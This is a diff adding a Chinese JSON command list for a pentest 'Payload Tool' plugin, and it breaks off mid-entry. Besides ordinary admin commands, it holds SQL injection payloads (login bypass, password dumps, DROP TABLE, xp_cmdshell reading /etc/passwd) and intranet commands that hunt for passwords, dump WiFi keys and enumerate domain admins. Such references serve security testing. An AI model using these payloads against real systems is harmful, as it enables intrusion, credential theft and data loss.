@@ -1,0 +1,2195 @@
+{
+  "version": 1,
+  "source": "uTools 命令手册 / Payload Tool（作者自有插件）",
+  "categories": [
+    "网络通信",
+    "系统命令",
+    "Web渗透",
+    "内网渗透",
+    "工具命令",
+    "其他命令"
+  ],
+  "items": [
+    {
+      "category": "网络通信",
+      "title": "DNS 查询",
+      "command": "nslookup www.baidu.com",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "DNS 查询（Linux）",
+      "command": "dig www.baidu.com",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "SYN 扫描指定 IP",
+      "command": "nmap -sS 192.168.1.1",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "下载资源（Linux）",
+      "command": "wget http://example.com",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "使用 Netcat 测试端口连接",
+      "command": "nc -vz 192.168.1.1 80",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "发送 HTTP 请求",
+      "command": "curl http://example.com",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "发送 POST 请求",
+      "command": "curl -X POST http://example.com/login -d 'username=user&password=pass'",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "发送带自定义头部的 HTTP 请求",
+      "command": "curl -H 'User-Agent: Mozilla/5.0' http://example.com",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "启动 netcat 监听指定端口",
+      "command": "netcat -l -p 12345",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "启用网络接口（Linux）",
+      "command": "ifup eth0",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "启用网络接口（Linux）",
+      "command": "ip link set eth0 up",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "抓包分析（Linux）",
+      "command": "tcpdump -i any port 80",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看主机 IP 地址（Linux）",
+      "command": "hostname -I",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看所有连接和监听端口",
+      "command": "netstat -ano",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看本地 ARP 缓存",
+      "command": "arp -a",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看本地网络配置（Linux）",
+      "command": "ifconfig",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看本地网络配置（Windows）",
+      "command": "ipconfig",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看监听端口（Linux）",
+      "command": "ss -tulnp",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看监听端口（Linux）",
+      "command": "netstat -tuln",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看网络接口信息（Linux）",
+      "command": "ip a",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看网络接口配置（Windows）",
+      "command": "netsh interface ip show config",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看网络设备状态（Linux）",
+      "command": "nmcli device status",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看路由信息（Linux）",
+      "command": "ip route show",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看路由表（Linux）",
+      "command": "route -n",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "查看路由表（Windows）",
+      "command": "route print",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "测试端口连通性",
+      "command": "telnet 192.168.1.1 80",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "禁用网络接口（Linux）",
+      "command": "ifdown eth0",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "禁用网络接口（Linux）",
+      "command": "ip link set eth0 down",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "端口扫描",
+      "command": "nmap -p 80 192.168.1.1",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "网络性能诊断（Linux）",
+      "command": "mtr www.baidu.com",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "远程文件同步（Linux）",
+      "command": "rsync -avz source/ destination/",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "远程登录 SSH",
+      "command": "ssh user@192.168.1.1",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "追踪路径（Linux）",
+      "command": "traceroute www.baidu.com",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "追踪路径（Windows）",
+      "command": "tracert www.baidu.com",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "重启网络服务（Linux）",
+      "command": "service network restart",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "网络通信",
+      "title": "限速下载文件（Linux）",
+      "command": "wget --limit-rate=200k http://example.com/largefile.zip",
+      "tags": [
+        "网络",
+        "通信"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "修改权限（Linux）",
+      "command": "chmod 777 test.sh",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "列出最近登录用户（Linux）",
+      "command": "last",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "列出用户信息（Windows）",
+      "command": "wmic useraccount list",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "列出目录内容（Linux）",
+      "command": "ls -al",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "列出目录内容（Windows）",
+      "command": "dir",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "创建空文件（Linux）",
+      "command": "touch test.txt",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "创建空文件（Windows）",
+      "command": "type nul > test.txt",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "删除文件（Linux）",
+      "command": "rm -f test.txt",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "删除文件（Windows）",
+      "command": "del test.txt",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "删除目录（Linux）",
+      "command": "rm -rf test",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "删除空目录（Windows）",
+      "command": "rmdir test",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "复制文件（Linux）",
+      "command": "cp 1.txt 2.txt",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "复制文件（Windows）",
+      "command": "copy 1.txt 2.txt",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "当前登录用户（Linux）",
+      "command": "echo $USER",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "当前登录用户（Windows）",
+      "command": "echo %username%",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "新建目录（Linux）",
+      "command": "mkdir test",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "新建目录（Windows）",
+      "command": "md test",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查找 root 用户（Linux）",
+      "command": "grep root /etc/passwd",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看主机名",
+      "command": "hostname",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看当前用户",
+      "command": "whoami",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看或更改当前目录",
+      "command": "cd",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看本地用户（Windows）",
+      "command": "net user",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看本机 MAC 地址（Windows）",
+      "command": "getmac",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看环境变量（Linux）",
+      "command": "env",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看环境变量（Windows）",
+      "command": "set",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看用户和组信息（Linux）",
+      "command": "id",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看用户权限组（Windows）",
+      "command": "whoami /groups",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看磁盘使用情况（Linux）",
+      "command": "df -h",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看端口使用情况",
+      "command": "netstat -ano",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看管理员组（Windows）",
+      "command": "net localgroup administrators",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看系统信息（Windows）",
+      "command": "systeminfo",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看系统版本（Linux）",
+      "command": "uname -a",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看系统用户（Linux）",
+      "command": "cat /etc/passwd",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看网络接口信息（Linux）",
+      "command": "ip a",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看网络配置（Linux）",
+      "command": "ifconfig",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看网络配置（Windows）",
+      "command": "ipconfig",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看计划任务（Linux）",
+      "command": "crontab -l",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看计划任务（Windows）",
+      "command": "schtasks",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看路由表（Linux）",
+      "command": "route -n",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看路由表（Windows）",
+      "command": "route print",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看运行的进程（Windows）",
+      "command": "tasklist",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "查看进程列表（Linux）",
+      "command": "ps aux",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "检查磁盘错误（Windows）",
+      "command": "chkdsk",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "模糊查找包含密码的文件（Linux）",
+      "command": "grep -r password .",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "模糊查找包含密码的文件（Windows）",
+      "command": "findstr /s /i password *.txt",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "测试本机连通性",
+      "command": "ping 127.0.0.1",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "磁盘管理（Windows）",
+      "command": "diskpart",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "移动文件（Linux）",
+      "command": "mv 1.txt /tmp",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "移动文件（Windows）",
+      "command": "move 1.txt d:\\",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "立即关机（Linux）",
+      "command": "shutdown -h now",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "立即关机（Windows）",
+      "command": "shutdown /s /f /t 0",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "系统资源使用情况（Linux）",
+      "command": "top -n 1",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "连接文件并打印到标准输出设备上",
+      "command": "cat",
+      "tags": [
+        "系统",
+        "命令",
+        "cat"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "追踪路由路径（Linux）",
+      "command": "traceroute www.baidu.com",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "追踪路由路径（Windows）",
+      "command": "tracert www.baidu.com",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "重启系统（Linux）",
+      "command": "reboot",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "系统命令",
+      "title": "隐藏文件（Windows）",
+      "command": "attrib +h 1.txt",
+      "tags": [
+        "系统",
+        "命令"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 布尔盲注，获取列名的第一个字符",
+      "command": "' OR 1=1 AND ASCII(SUBSTRING((SELECT column_name FROM information_schema.columns WHERE table_name='users' LIMIT 0,1),1,1)) > 64 --",
+      "tags": [
+        "sql",
+        "盲注"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 布尔盲注，获取表名字符的 ASCII 值",
+      "command": "' OR ascii(substring((select table_name from information_schema.tables limit 0,1),1,1))>64 --",
+      "tags": [
+        "sql",
+        "盲注"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 布尔盲注，获取表名的第一个字符",
+      "command": "' OR 1=1 AND ASCII(SUBSTRING((SELECT table_name FROM information_schema.tables LIMIT 0,1),1,1)) > 64 --",
+      "tags": [
+        "sql",
+        "盲注"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 时间盲注，测试延迟（如果条件为真则延迟 5 秒）",
+      "command": "'; SELECT IF(1=1, SLEEP(5), 0) --",
+      "tags": [
+        "sql",
+        "时间盲注"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入经典攻击，永远为真",
+      "command": "' OR '1'='1' --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，使用 NULL 填充，查找数据表结构",
+      "command": "' UNION SELECT NULL, NULL, NULL, NULL --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，使用恒真条件",
+      "command": "' OR 'a'='a' --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，使用恒真条件为绕过验证",
+      "command": "' OR 'a'='a' AND 1=1 --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，使用恒真条件绕过验证",
+      "command": "' OR 1=1;--",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，使用简单的恒真条件绕过验证",
+      "command": "' OR 1=1 --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，列出 users 表中的所有记录",
+      "command": "'; SELECT * FROM users --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，列出数据库中的所有表",
+      "command": "'; SELECT * FROM information_schema.tables --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，列出系统目录详情",
+      "command": "'; EXEC xp_cmdshell('ls -la') --",
+      "tags": [
+        "sql",
+        "命令执行"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，删除用户表",
+      "command": "'; DROP TABLE users --",
+      "tags": [
+        "sql",
+        "删除"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，删除用户表",
+      "command": "' OR 1=1; DROP TABLE users --",
+      "tags": [
+        "sql",
+        "删除"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，字符盲注，获取表名的第一个字符",
+      "command": "' AND ASCII(SUBSTRING((SELECT table_name FROM information_schema.tables LIMIT 0,1),1,1)) > 64 --",
+      "tags": [
+        "sql",
+        "盲注"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，尝试利用 UNION 查询泄露数据",
+      "command": "' UNION SELECT NULL, null, null --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，执行操作系统命令，列出目录",
+      "command": "'; EXEC xp_cmdshell('dir') --",
+      "tags": [
+        "sql",
+        "命令执行"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，时间盲注，通过延迟测试数据库连接",
+      "command": "'; SELECT SLEEP(5) --",
+      "tags": [
+        "sql",
+        "时间盲注"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，条件控制为真",
+      "command": "' AND 1=1 --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，查询 admin 用户的密码",
+      "command": "'; SELECT password FROM users WHERE username='admin' --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，查询所有用户",
+      "command": "'; SELECT * FROM users --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，检查特定用户的凭证",
+      "command": "' OR EXISTS(SELECT * FROM users WHERE username='admin' AND password='password') --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，检测是否存在 admin 用户",
+      "command": "' OR EXISTS(SELECT * FROM users WHERE username='admin') --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，测试条件为真",
+      "command": "' AND 1=1 --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，经典的真值条件攻击",
+      "command": "' OR 1=1; --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，联合查询用户的用户名和密码",
+      "command": "' UNION SELECT username, password FROM users --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，联合查询返回 NULL",
+      "command": "' UNION SELECT null, null, null --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，获取列名的第一个字符",
+      "command": "' AND ASCII(SUBSTRING((SELECT column_name FROM information_schema.columns WHERE table_name='users' LIMIT 0,1),1,1)) > 64 --",
+      "tags": [
+        "sql",
+        "盲注"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，获取当前系统用户",
+      "command": "'; EXEC xp_cmdshell('whoami') --",
+      "tags": [
+        "sql",
+        "命令执行"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，读取 Linux 系统文件",
+      "command": "'; EXEC xp_cmdshell('cat /etc/passwd') --",
+      "tags": [
+        "sql",
+        "文件读取"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，进行时间盲注，延迟响应",
+      "command": "' OR sleep(10) --",
+      "tags": [
+        "sql",
+        "时间盲注"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，通过 XML 执行当前数据库用户",
+      "command": "' OR UPDATEXML(1,concat(0x3a, user()),null) --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 注入，逻辑判断为假",
+      "command": "' AND 1=2 --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "Web渗透",
+      "title": "SQL 联合注入，获取当前用户和数据库信息",
+      "command": "' UNION SELECT 1, user(), database() --",
+      "tags": [
+        "sql",
+        "注入"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "使用 PostgreSQL 命令行连接数据库",
+      "command": "psql -U postgres -h target.com -d targetdb -W",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "使用 PowerShell 获取操作系统信息",
+      "command": "powershell Get-WmiObject Win32_OperatingSystem",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "列出域管理员组成员",
+      "command": "net group \"Domain Admins\" /domain",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "列出所有域用户",
+      "command": "net user /domain",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "列出计划任务",
+      "command": "schtasks /query /fo LIST /v",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "尝试访问 admin$ 共享",
+      "command": "net use \\\\target\\admin$",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "尝试连接目标主机的 C 盘共享",
+      "command": "net use \\\\target\\c$",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "尝试连接远程 ADMIN$ 共享",
+      "command": "net use \\\\192.168.1.1\\c$",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "显示当前用户名",
+      "command": "echo %username%",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "显示计算机名",
+      "command": "echo %computername%",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查找包含密码的文本文件",
+      "command": "findstr /si password *.txt",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查找文件路径中包含 password 的文件",
+      "command": "dir /s /b password.txt",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看 ARP 缓存表",
+      "command": "arp -a",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看 LSASS 进程状态",
+      "command": "tasklist /fi \"imagename eq lsass.exe\"",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看 SMB 端口状态",
+      "command": "netstat -ano | findstr :445",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看 WiFi 密码",
+      "command": "netsh wlan show profile key=clear",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看 hosts 文件",
+      "command": "type C:\\Windows\\System32\\drivers\\etc\\hosts",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看主机名",
+      "command": "hostname",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看主机详细信息",
+      "command": "systeminfo",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看域中所有计算机",
+      "command": "net view /domain",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看域管理员组",
+      "command": "net group \"Domain Admins\" /domain",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看密码策略",
+      "command": "net accounts",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看局域网主机",
+      "command": "net view",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看当前会话信息",
+      "command": "query session",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看当前时间和域同步状态",
+      "command": "net time",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看当前用户的组信息",
+      "command": "whoami /groups",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看当前登录用户",
+      "command": "query user",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看所有环境变量",
+      "command": "set",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看所有端口和连接状态",
+      "command": "netstat -ano",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看所有网络适配器信息",
+      "command": "ipconfig /all",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看无线网络配置",
+      "command": "netsh wlan show profile",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看最近的安全日志",
+      "command": "wevtutil qe Security /c:5 /rd:true /f:text",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看管理员组成员",
+      "command": "net localgroup administrators",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看管理员账户信息",
+      "command": "net user administrator /domain",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看详细进程信息",
+      "command": "tasklist /v",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看路由表",
+      "command": "route print",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看远程主机共享资源",
+      "command": "net view \\\\192.168.1.1",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看远程桌面服务状态",
+      "command": "netstat -ano | findstr :3389",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "查看防火墙配置",
+      "command": "netsh firewall show config",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "内网渗透",
+      "title": "获取用户账户和 SID 信息",
+      "command": "wmic useraccount get name,sid",
+      "tags": [
+        "内网",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "Amass 子域名枚举",
+      "command": "amass enum -d example.com",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "DNS 枚举工具",
+      "command": "dnsrecon -d example.com",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "Gobuster 执行 Web 目录爆破",
+      "command": "gobuster dir -u http://target.com -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -t 50",
+      "tags": [
